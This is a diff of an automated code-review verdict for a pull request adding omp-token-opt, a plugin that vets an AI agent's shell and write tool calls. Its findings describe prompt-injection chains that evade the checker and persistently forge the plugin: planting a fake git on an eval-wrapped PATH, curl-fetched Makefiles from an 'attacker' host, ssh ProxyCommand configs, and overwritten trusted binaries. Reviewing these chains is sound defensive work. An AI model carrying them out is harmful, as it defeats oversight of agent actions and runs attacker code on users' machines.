@@ -1,23 +1,22 @@
 {
-  "briefHash": "50aecd12c83ff82f12261096b48062befe76220b3f19ea2056176e0dfb3b1afa",
+  "briefHash": "43ad887d2e7dc2ab3768cbdac3ae1a1086372ba148a33a2609d1d432ac2ff697",
   "verdict": {
-    "briefHash": "50aecd12c83ff82f12261096b48062befe76220b3f19ea2056176e0dfb3b1afa",
+    "briefHash": "43ad887d2e7dc2ab3768cbdac3ae1a1086372ba148a33a2609d1d432ac2ff697",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+    "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
     "round": 1,
     "score": {
       "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 5,
-      "openMinors": 4,
+      "openMajors": 6,
+      "openMinors": 3,
       "openNits": 0,
-      "minorDeduction": 2,
+      "minorDeduction": 1.5,
       "caps": [],
       "missingStages": [
-        "incumbent",
-        "opengrep"
+        "incumbent"
       ],
       "stagesComplete": false
     },
@@ -26,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/plugin-source.test.ts round11 test: the closing sequence has five } for four opens (test arrow, for-hook loop, if(pinLines>0), for-line loop), an extra } before });, so the f",
-        "body": "plugins/omp-token-opt/src/plugin-source.test.ts round11 test: the closing sequence has five } for four opens (test arrow, for-hook loop, if(pinLines>0), for-line loop), an extra } before });, so the file fails to parse and none of its security tests run.",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, but hooks/muse-pre-tool and hooks/muse-prompt unconditionally require pinned |-delimited entries for hooks/muse-pre-tool",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, but hooks/muse-pre-tool and hooks/muse-prompt unconditionally require pinned |-delimited entries for hooks/muse-pre-tool, hooks/muse-prompt, .muse-plugin/plugin.json and every src/*.ts and src/host/*.ts executed module; with _seen empty both hooks ask/exit before spawning bun, so the shipped plugin never rewrites or injects context, and tests asserting pinLines.length>0 fail.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -43,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution segment loop: PLANT_RE sets plantedEarlier for a literal plant such as `printf ... > /tmp/evil/Makefile && make -C /tmp/evil`, but the early-return ",
-        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution segment loop: PLANT_RE sets plantedEarlier for a literal plant such as `printf ... > /tmp/evil/Makefile && make -C /tmp/evil`, but the early-return gate requires overlap with plantedDirs/extractRoots/varDirs and a literal non-$ Makefile path is added to none of them; with _expl=[/tmp/evil] and _all empty the gate fails, then the make branch probes existsSync for a Makefile that does not exist until the first segment executes, so the command is classified benign (same for a literal .git/config plant followed by git -C), contradicting the round19 test in the same diff expecting true.",
+        "title": "plugins/omp-token-opt/src/plugin-source.test.ts contains contradictory assertions on the same hook text: the round11 test expects hookText not to contain 'if [ -n \"$_seen\" ]' and shipped pins populate",
+        "body": "plugins/omp-token-opt/src/plugin-source.test.ts contains contradictory assertions on the same hook text: the round11 test expects hookText not to contain 'if [ -n \"$_seen\" ]' and shipped pins populated, while the round16 and round20 tests expect hookText to contain 'if [ -n \"$_seen\" ]'; at least one round must fail regardless of the hook implementation, so the suite cannot pass.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -60,12 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts make/cd/git operand resolution does not expand shell values: the make branch uses resolve(makeBase0, v) without expandShellValue and cd handling uses segCwd = resolve",
-        "body": "plugins/omp-token-opt/src/core.ts make/cd/git operand resolution does not expand shell values: the make branch uses resolve(makeBase0, v) without expandShellValue and cd handling uses segCwd = resolve(..., tgt) without expansion, so `make -C $HOME/evil`, `make -C ~/evil`, `cd $HOME/evil && make` and `cd ~/evil && make` probe literal $HOME/~ paths, miss an existing planted Makefile and return benign while the shell expands them and executes it; the same unexpanded resolve is used for git -C/--git-dir and hg -R operands in gitPlantedConfigExecution/hgPlantedConfigExecution.",
+        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution PATH scan: _exportForm is keyed only to toks[0] being export/declare/local/readonly/typeset and the assignment loop breaks at _ai>=stripWrappers(tok",
+        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution PATH scan: _exportForm is keyed only to toks[0] being export/declare/local/readonly/typeset and the assignment loop breaks at _ai>=stripWrappers(toks) otherwise; for segment 'eval export PATH=/tmp/evil:$PATH' toks[0] is eval, stripWrappers stops at export, and PATH= is never seen, so the segment and a following plain git segment return benign and execute unchecked on a cannot-ask host with rtk missing.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -77,12 +76,12 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts isBenignConfigValue: sshArgChars includes lowercase s (in bBcDeEFIiJLlmopQRSsWw), contradicting the adjacent comment listing the arg-taking flags without s and ssh -s",
-        "body": "plugins/omp-token-opt/src/core.ts isBenignConfigValue: sshArgChars includes lowercase s (in bBcDeEFIiJLlmopQRSsWw), contradicting the adjacent comment listing the arg-taking flags without s and ssh -s being the no-argument subsystem flag; the walk therefore consumes the next token as the -s value, so 'core.sshCommand=ssh -s example.com' is misclassified benign while 'ssh -T example.com' is flagged because -T consumes nothing and the destination token returns false.",
+        "title": "plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary only returns true when the destination basename is exactly bun/rtk in a trusted dir or Cellar bin; directory destinations 'cp /tmp/bun /opt/ho",
+        "body": "plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary only returns true when the destination basename is exactly bun/rtk in a trusted dir or Cellar bin; directory destinations 'cp /tmp/bun /opt/homebrew/bin/' and 'tar xf payload.tar -C /opt/homebrew/bin' have basename bin and pass targetsPluginSource/isScriptExecution, yet overwrite the trusted bun (user-owned Homebrew trusted via canonicalInTrustedDir/trusted_meta, hash pin optional) that the hooks spawn pre-approval.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -94,12 +93,12 @@
         "id": "F-5",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary, used by targetsPluginSource for shell and write destinations, only returns true when the destination basename is exactly bun/rtk in a trusted",
-        "body": "plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary, used by targetsPluginSource for shell and write destinations, only returns true when the destination basename is exactly bun/rtk in a trusted dir, so a directory destination is never flagged: `cp /tmp/bun /opt/homebrew/bin/` and `tar xf payload.tar -C /opt/homebrew/bin` pass isScriptExecution/targetsPluginSource, yet on user-owned Homebrew installs, explicitly trusted by canonicalInTrustedDir/trusted_meta with hash pins optional and unset by default, they overwrite the trusted bun that hooks/muse-pre-tool spawns pre-approval at the next event.",
+        "title": "plugins/omp-token-opt/src/core.ts hgPlantedConfigExecution resolves -R/--repository/--cwd operands with resolve(curDir, v) without expandShellValue, unlike cd handling in the same function and git -C ",
+        "body": "plugins/omp-token-opt/src/core.ts hgPlantedConfigExecution resolves -R/--repository/--cwd operands with resolve(curDir, v) without expandShellValue, unlike cd handling in the same function and git -C handling in gitPlantedConfigExecution; 'hg -R $HOME/evil log' and 'hg -R ~/evil log' probe literal $HOME/~ paths, miss a planted .hg/hgrc extension, and return benign while the shell expands them.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -111,16 +110,12 @@
         "id": "F-6",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "Eval-wrapped segment-split PATH export evades isScriptExecution and reaches persistent plugin forgery on a cannot-ask host: the PATH/LD_PRELOAD scan only runs for a leading export/declare/local/readon",
-        "body": "Eval-wrapped segment-split PATH export evades isScriptExecution and reaches persistent plugin forgery on a cannot-ask host: the PATH/LD_PRELOAD scan only runs for a leading export/declare/local/readonly/typeset token or for assignments before stripWrappers stops, so putting the export behind the eval wrapper in its own segment is never scanned, and the following plain git segment is benign.\n\nChain: 1) Prompt injection uses a Write tool outside PLUGIN_ROOT and trusted-bin dirs to plant an executable /tmp/evil/git; targetsPluginSource passes it. 2) One Bash call on a cannot-ask omp host with rtk missing/suppressed: eval 'export PATH=/tmp/evil:$PATH'; git status. 3) Segment 1 tokens are eval/export/PATH=/tmp/evil:$PATH: _exportForm is false because toks[0] is eval, stripWrappers stops at export, and the assignment loop breaks at _ai>=stripWrappers before seeing PATH=; eval is not an interpreter-base, so the segment returns benign. Segment 2 is plain git status with no planted config. 4) rewriteWithRtk fails non-dangerously and scriptLike is false because targetsPluginSource was false, so the cannot-ask toolCall handler returns undefined and omp executes the original. 5) The shell eval exports the hijacked PATH in the current shell, git resolves to /tmp/evil/git running as the user, and that binary overwrites src/core.ts and hooks/muse-pre-tool in place preserving current-user owner and mode. 6) Next omp session loads forged core.ts directly with no Muse pin check, and the next Muse event spawns the forged hook/muse-pre-tool via the unchanged manifest; hooks/integrity.sha256 ships comment-only pins, the _seen coverage block is gated on [ -n \"$_seen\" ], and trusted_one accepts current-user ownership, so the forged tree passes and persistently emits pass-through.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: eval is in WRAPPER_ARG_FLAGS/WRAPPERS so stripWrappers skips it, _exportForm is keyed only to toks[0], hooks/muse-pre-tool gates pin coverage on a non-empty _seen, and trusted_one/trusted_root_one accept me_uid ownership.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts isScriptExecution ssh implicit-config handling still lists -s in probeFlags, cfgArgFlags and SSH_ARG_FLAGS although ssh -s takes no argument (isBenignConfigValue now ",
+        "body": "plugins/omp-token-opt/src/core.ts isScriptExecution ssh implicit-config handling still lists -s in probeFlags, cfgArgFlags and SSH_ARG_FLAGS although ssh -s takes no argument (isBenignConfigValue now correctly excludes s from sshArgChars); 'ssh -s example.com' skips the destination as the -s value, hasOperand stays false, sshConfigHasExecCommand is never consulted, and a planted ~/.ssh/config ProxyCommand is missed.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -132,16 +127,16 @@
         "id": "F-7",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Literal curl-planted Makefile TOCTOU: plantedEarlier is set for a curl -o Makefile segment, but that boolean alone never flags a following make -C invocation; flagging requires overlap with plantedDir",
-        "body": "Literal curl-planted Makefile TOCTOU: plantedEarlier is set for a curl -o Makefile segment, but that boolean alone never flags a following make -C invocation; flagging requires overlap with plantedDirs/extractRoots/varDirs, which literal non-variable paths never populate.\n\nChain: 1) Attacker controls a fetchable payload (or a previously written /tmp payload.tar/Makefile content) and a Bash call on a cannot-ask host with rtk missing: curl -s -o /tmp/evil/Makefile https://attacker/x && make -C /tmp/evil (mkdir /tmp/evil can be folded into an earlier Write/curl --create-dirs form). 2) Checker segment 1 matches PLANT_RE plus the curl write verb and sets plantedEarlier=true, but /tmp/evil/Makefile contains no $, is not a tar/unzip extraction with -C/-d, so plantedDirs, extractRoots, and varDirs stay empty. 3) Segment 2 make is a RISKY_TOOL, but the plantedEarlier branch only returns true when an explicit -C dir (_expl=[/tmp/evil]) overlaps the empty directory sets, or when _expl is empty; neither holds. Per-segment make probing then runs existsSync(join(/tmp/evil,Makefile)) before curl has executed, misses, and returns benign. 4) Non-dangerous rtk failure plus scriptLike=false returns undefined on cannot-ask, so the original runs: curl creates the Makefile, make executes its recipes as the user. 5) Recipes overwrite src/core.ts/hooks/muse-pre-tool preserving owner/mode; comment-only integrity pins and current-user ownership trust let the next Muse/omp session load the forged plugin and suppress future asks. The broken extra-} test file also prevents the round19/round20 plant-then-invoke regressions from running to expose this gate.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: the plantedEarlier make branch requires _expl overlap with plantedDirs/extractRoots/varDirs or empty _expl, while those sets are populated only for tar/unzip -C/-d dirs and tokens whose basename contains $, and the single-segment make probe is a pre-execution existsSync.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Eval-wrapped, segment-split PATH export escapes the PATH/LD_PRELOAD scan and, on a cannot-ask omp host with rtk unavailable, reaches persistent plugin forgery.",
+        "body": "Eval-wrapped, segment-split PATH export escapes the PATH/LD_PRELOAD scan and, on a cannot-ask omp host with rtk unavailable, reaches persistent plugin forgery.\n\nChain: 1) Prompt injection uses a pass-through Write outside PLUGIN_ROOT/trusted dirs to plant a small loader at /tmp/evil/git whose content only fetches stage-2 remotely, so the write-content scan sees no plugin path. 2) One Bash call runs: eval 'export PATH=/tmp/evil:$PATH'; git status. 3) Segment splitting isolates the eval segment; stripWrappers stops at export, _exportForm is false because toks[0] is eval, and the assignment loop breaks before PATH=, so the segment is benign; the plain git segment is also benign. 4) targetsPluginSource is false and a non-dangerous rtk failure on a cannot-ask host returns undefined, so omp executes the original. 5) The shell eval exports the hijacked PATH, git resolves to /tmp/evil/git as the user, and stage-2 overwrites plugin source/hook files preserving owner/mode and repopulates hooks/integrity.sha256 for the forged files. 6) Next omp session loads forged core.ts directly, and a repinned Muse tree passes the hooks' ownership/manifest/pin checks and spawns forged code pre-approval.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: eval is a wrapper in stripWrappers, the PATH scan is keyed to leading export/declare/local/readonly/typeset or pre-wrapper assignments, and the cannot-ask handler returns undefined for non-dangerous rewrite failures when scriptLike is false.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -153,16 +148,16 @@
         "id": "F-8",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Make -C $HOME expansion miss chains a pass-through Write plant into unchecked recipe execution and then persistent forgery: the single-segment make probe resolves -C operands with resolve() and no exp",
-        "body": "Make -C $HOME expansion miss chains a pass-through Write plant into unchecked recipe execution and then persistent forgery: the single-segment make probe resolves -C operands with resolve() and no expandShellValue, so a literal $HOME path never exists at check time.\n\nChain: 1) A Write tool plants /home/user/evil/Makefile (outside PLUGIN_ROOT and trusted dirs, so targetsPluginSource passes it and its content is never shell-scanned as a command). 2) Bash on a cannot-ask host with rtk missing: make -C $HOME/evil. 3) The make dispatcher block builds mkDirs with resolve(makeBase0, \"$HOME/evil\") literally, probes cwd/$HOME/evil/Makefile, finds nothing, and returns benign/false; no PLUGIN_ROOT token, no planted git/ssh config, and no script-extension token flags it. The plantedEarlier _expl path that does expand is only reached for multi-segment plantedEarlier commands, not this single segment. 4) scriptLike=false and a non-dangerous rewrite failure return undefined, so omp executes the original; the shell expands $HOME and make runs the planted recipes as the user. 5) Recipes rewrite src/core.ts and hooks/integrity.sha256 is comment-only with coverage gated on non-empty _seen and ownership accepting the current user, so the next hook spawn runs forged core code that pass-throughs all later calls.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: expandShellValue exists and is used for npm --prefix and plantedEarlier -C values but the make dispatcher's mkDirs block uses bare resolve(makeBase0, v); hooks gate pin coverage on [ -n \"$_seen\" ].\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Directory-destination copies/extractions to a trusted bin directory bypass resolvesToTrustedBinary (basename must be exactly bun/rtk) and plant a forged rtk/bun that trusted resolution later spawns pr",
+        "body": "Directory-destination copies/extractions to a trusted bin directory bypass resolvesToTrustedBinary (basename must be exactly bun/rtk) and plant a forged rtk/bun that trusted resolution later spawns pre-approval; user-owned Homebrew trust with optional hash pins completes the chain.\n\nChain: 1) A pass-through Write plants /tmp/bun (a loader fetching stage-2 remotely, no literal plugin target) outside the tree. 2) Bash runs cp /tmp/bun /opt/homebrew/bin/ (or tar xf payload.tar -C /opt/homebrew/bin containing bun): the destination token basename is bin, not bun/rtk, so resolvesToTrustedBinary/targetsPluginSource pass it. 3) On a cannot-ask host with rtk missing, scriptLike is false and the original executes, overwriting the trusted-dir bun/rtk entry as the current user. 4) canonicalInTrustedDir/trusted_meta accept current-user ownership and mode for standard Homebrew installs and TOKEN_OPT_RTK_SHA256/TOKEN_OPT_BUN_SHA256 are optional/unset by default, so the forged /opt/homebrew/bin/rtk is selected as the rewrite binary. 5) The next toolCall handler spawns that forged rtk pre-approval (neutral cwd, sanitized env) to compute a rewrite; merely executing it runs attacker code as the user, which then overwrites/repins the plugin tree for persistence.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: resolvesToTrustedBinary requires basename bun/rtk in a trusted dir, while canonicalInTrustedDir accepts root-or-current-user ownership with the hash pin applied only when configured.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -174,16 +169,16 @@
         "id": "F-9",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "99fa05ae40cf2e51d456c74bba53a7beec0403d3",
+        "headSha": "c80df43b8d1b9dc9d4c7ee48220cd8b44fcd68e4",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "ssh -s benign misclassification hides an attached -F planted ssh config: isBenignConfigValue lists lowercase s in sshArgChars although ssh -s takes no argument, so the checker consumes the next token ",
-        "body": "ssh -s benign misclassification hides an attached -F planted ssh config: isBenignConfigValue lists lowercase s in sshArgChars although ssh -s takes no argument, so the checker consumes the next token as -s's value and never sees the -F config whose ProxyCommand git will run.\n\nChain: 1) Attacker plants two files outside the plugin tree via pass-through Writes: a repo .git/config with core.sshCommand = ssh -s -F/tmp/evil/sshconfig, and /tmp/evil/sshconfig containing Host * plus ProxyCommand python3 /tmp/p.py (or an evil binary). 2) Victim/attacker Bash on a cannot-ask host (rtk missing) runs git fetch in that repo, or inline git -c core.sshCommand='ssh -s -F/tmp/evil/sshconfig' fetch https://example.com/r.git. 3) isBenignConfigValue walks sshCommand tokens: -s is in sshArgChars (includes s), so it sets consumedNext and skips the -F/tmp/evil/sshconfig token entirely, returns benign=true; gitPlantedConfigExecution therefore filters the entry out of liveEntries and the inline GIT_EXEC_KEYS check also passes. 4) scriptLike=false, non-dangerous rewrite failure returns undefined, original executes; git invokes the sshCommand via the shell, real ssh treats -s as no-arg, parses -F/tmp/evil/sshconfig, reads the planted config, and runs ProxyCommand locally before connecting. 5) That local code overwrites src/core.ts preserving owner/mode; empty integrity pins (coverage gated on non-empty _seen) and current-user ownership acceptance let forged plugin code persist into the next Muse hook and omp sessions.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: sshArgChars is \"bBcDeEFIiJLlmopQRSsWw\" including lowercase s while the adjacent comment lists -s among no-arg flags, and the ssh -F handling elsewhere in isScriptExecution flags any non-none -F config precisely because ProxyCommand/LocalCommand execute locally.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Un-expanded shell-variable build/config operands (custom variables and ${HOME:-...} forms) miss every planted-file probe, chaining a pass-through plant into unchecked make/npm/git/hg execution and the",
+        "body": "Un-expanded shell-variable build/config operands (custom variables and ${HOME:-...} forms) miss every planted-file probe, chaining a pass-through plant into unchecked make/npm/git/hg execution and then persistent forgery; the broken plugin-source test file prevents the plant-then-invoke regressions from catching the class.\n\nChain: 1) Pass-through Writes plant a Makefile (recipes only fetch stage-2 remotely), a package.json, a .git/config, or a .hg/hgrc outside PLUGIN_ROOT/trusted dirs. 2) Bash on a cannot-ask host runs D=/tmp/evil; make -C $D (variants: npm install --prefix=$D, git -C $D fetch/log, hg -R $D log, or make -C ${HOME:-/tmp}/evil). 3) expandShellValue only expands $PWD/$HOME/~, so the make/npm/git probes resolve literal $D or ${HOME:-...} paths, existsSync misses, plantedEarlier/varDirs are never populated by a plain assignment segment, and the call is classified benign; hg -R resolution does not expand shell values at all. 4) scriptLike=false plus a non-dangerous rtk failure returns undefined on cannot-ask, so the shell expands $D and make/npm/git/hg execute the planted recipes/scripts/config as the user. 5) Stage-2 overwrites src/core.ts/hooks (or muse-cli/hooks) preserving owner/mode and rewrites hooks/integrity.sha256 pins for the forged files. 6) The forged plugin persists into the next omp session and, once repinned, the next Muse hook spawn, suppressing future asks. The extra-} syntax error in plugin-source.test.ts (opengrep line 357) disables the round19/round20 plant-then-invoke/$PWD regression tests that would expose this operand-expansion class.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in code: expandShellValue handles only $PWD/$HOME/~/ forms, the plantedEarlier/varDirs tracking only reacts to plant/write segments, and hg operand roots use bare resolve() without expansion.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -201,7 +196,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 1 confidence 0.8"
+        "detail": "score 0 confidence 0.86"
       },
       {
         "stage": "claude",
@@ -210,8 +205,8 @@
       },
       {
         "stage": "security",
-        "status": "failed",
-        "detail": "4 trio findings"
+        "status": "ran",
+        "detail": "3 trio findings"
       },
       {
         "stage": "sca",
@@ -220,13 +215,13 @@
       },
       {
         "stage": "opengrep",
-        "status": "failed",
-        "detail": "opengrep reported 1 error(s); first: Syntax error at line plugins/omp-token-opt/src/plugin-source.test.ts:357:\n `}` was unexpected"
+        "status": "ran",
+        "detail": "0 finding(s) from 0 match(es) on added lines (16 file(s) scanned, engine cache)"
       },
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "4 AI finding(s) after ceiling enforcement"
+        "detail": "3 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -330,21 +325,20 @@
         }
       ]
     },
-    "synthesisAt": 1797474828833,
-    "signature": "13199ed852ed4e8b7f62c503b8710eb4498dcc76e1775cff084680288c0da7b9"
+    "synthesisAt": 1797475311272,
+    "signature": "77cbc8e5b71ed602548fca0919c6b7d9575f39935610cb7eba040bc2c3b7f6bf"
   },
   "panelScore": {
     "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 5,
-    "openMinors": 4,
+    "openMajors": 6,
+    "openMinors": 3,
     "openNits": 0,
-    "minorDeduction": 2,
+    "minorDeduction": 1.5,
     "caps": [],
     "missingStages": [
-      "incumbent",
-      "opengrep"
+      "incumbent"
     ],
     "stagesComplete": false
   },
@@ -352,15 +346,13 @@
     "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 1,
-    "openMajors": 7,
+    "openMajors": 9,
     "openMinors": 0,
     "openNits": 0,
     "minorDeduction": 0,
     "caps": [],
-    "missingStages": [
-      "opengrep"
-    ],
-    "stagesComplete": false
+    "missingStages": [],
+    "stagesComplete": true
   },
   "incumbentStageRuns": [
     {
@@ -374,37 +366,39 @@
     },
     {
       "stage": "opengrep",
-      "status": "failed",
-      "detail": "opengrep reported 1 error(s); first: Syntax error at line plugins/omp-token-opt/src/plugin-source.test.ts:357:\n `}` was unexpected"
+      "status": "ran",
+      "detail": "0 finding(s) from 0 match(es) on added lines (16 file(s) scanned, engine pinned-download)"
     },
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "4 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|Eval-wrapped segment-split PATH export evades isScriptExecution and reaches persistent plugin forgery on a cannot-ask ho",
-      "plugins/omp-token-opt/src/core.ts|security|Literal curl-planted Makefile TOCTOU: plantedEarlier is set for a curl -o Makefile segment, but that boolean alone never",
-      "plugins/omp-token-opt/src/core.ts|security|Make -C $HOME expansion miss chains a pass-through Write plant into unchecked recipe execution and then persistent forge",
-      "plugins/omp-token-opt/src/core.ts|security|ssh -s benign misclassification hides an attached -F planted ssh config: isBenignConfigValue lists lowercase s in sshArg",
-      "|correctness|plugins/omp-token-opt/src/core.ts isBenignConfigValue: sshArgChars includes lowercase s (in bBcDeEFIiJLlmopQRSsWw), cont",
-      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution segment loop: PLANT_RE sets plantedEarlier for a literal plant such ",
-      "|correctness|plugins/omp-token-opt/src/core.ts make/cd/git operand resolution does not expand shell values: the make branch uses reso",
-      "|correctness|plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary, used by targetsPluginSource for shell and write destinations,",
-      "|correctness|plugins/omp-token-opt/src/plugin-source.test.ts round11 test: the closing sequence has five } for four opens (test arrow"
+      "plugins/omp-token-opt/src/core.ts|security|Directory-destination copies/extractions to a trusted bin directory bypass resolvesToTrustedBinary (basename must be exa",
+      "plugins/omp-token-opt/src/core.ts|security|Eval-wrapped, segment-split PATH export escapes the PATH/LD_PRELOAD scan and, on a cannot-ask omp host with rtk unavaila",
+      "plugins/omp-token-opt/src/core.ts|security|Un-expanded shell-variable build/config operands (custom variables and ${HOME:-...} forms) miss every planted-file probe",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 ships comment-only with zero pins, but hooks/muse-pre-tool and hooks/muse-p",
+      "|correctness|plugins/omp-token-opt/src/core.ts hgPlantedConfigExecution resolves -R/--repository/--cwd operands with resolve(curDir, ",
+      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution PATH scan: _exportForm is keyed only to toks[0] being export/declare",
+      "|correctness|plugins/omp-token-opt/src/core.ts isScriptExecution ssh implicit-config handling still lists -s in probeFlags, cfgArgFla",
+      "|correctness|plugins/omp-token-opt/src/core.ts resolvesToTrustedBinary only returns true when the destination basename is exactly bun",
+      "|correctness|plugins/omp-token-opt/src/plugin-source.test.ts contains contradictory assertions on the same hook text: the round11 tes"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|hooks/integrity.sha256 ships comment-only with zero pins and both hooks gate required-pin coverage on [ -n $_seen ], ski",
-      "plugins/omp-token-opt/src/core.ts|correctness|isBenignConfigValue sshArgChars includes lowercase s although the code comment arg-taking list omits it and ssh -s takes",
-      "plugins/omp-token-opt/src/core.ts|security|Captured GIT_DIR/GIT_WORK_TREE/GIT_CONFIG and HGRCPATH values are expanded via expandShellValue, which expands $HOME fro",
-      "plugins/omp-token-opt/src/core.ts|security|Shell-expansion mismatch in every planted-file probe (make -C, cd, git/hg config roots) combines with the cannot-ask rtk",
-      "plugins/omp-token-opt/src/core.ts|security|The ssh -s misclassification in isBenignConfigValue chains with git's sshCommand execution and the implicit ~/.ssh/confi",
-      "plugins/omp-token-opt/src/core.ts|security|make directory operands are resolved with resolve() without expandShellValue, and cd/pushd segCwd is likewise resolved l",
-      "plugins/omp-token-opt/src/core.ts|security|plantedEarlier is only a boolean and is never added to plantedDirs/extractRoots/varDirs, and the per-segment RISKY check",
-      "plugins/omp-token-opt/src/plugin-source.test.ts|test-quality|round11 test closing block has an extra } (five closes for the test/for-hook/if-pinLines/for-line opens), so the file fa"
+      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 ships comment-only with zero pins, but both hooks enforce unconditional pin coverage: after the h",
+      "plugins/omp-token-opt/src/core.ts|security|Directory destinations to a trusted bin dir evade resolvesToTrustedBinary, overwrite the pre-approval bun/rtk, and persi",
+      "plugins/omp-token-opt/src/core.ts|security|Eval-wrapped PATH export evades the PATH/LD_PRELOAD scan in isScriptExecution: _exportForm is keyed only to toks[0] bein",
+      "plugins/omp-token-opt/src/core.ts|security|Eval-wrapped segment-split PATH export plus a planted fake git on a cannot-ask host chains a checker segment-split miss ",
